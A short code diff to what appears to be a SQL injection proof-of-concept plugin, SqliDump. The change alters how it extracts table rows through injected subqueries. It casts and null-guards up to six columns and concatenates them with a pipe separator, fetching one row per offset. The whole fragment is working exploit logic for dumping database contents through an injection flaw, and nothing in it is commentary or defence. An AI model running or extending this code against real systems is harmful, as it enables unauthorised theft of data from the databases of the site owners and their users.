@@ -346,9 +346,9 @@ class SqliDump(PocPlugin):
     def _rows(self, read, schema: str, table: str, columns: list,
               limit: int) -> list:
         lines = []
-        picked = ["`" + item + "`" for item in columns[:4]]
-        if not picked or limit <= 0:
+        if not columns or limit <= 0:
             return lines
+        picked = [f"IFNULL(CAST(`{item}` AS CHAR),0x2d)" for item in columns[:6]]
         for offset in range(limit):
             row = read("(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
                        f"`{schema}`.`{table}` LIMIT {offset},1)")
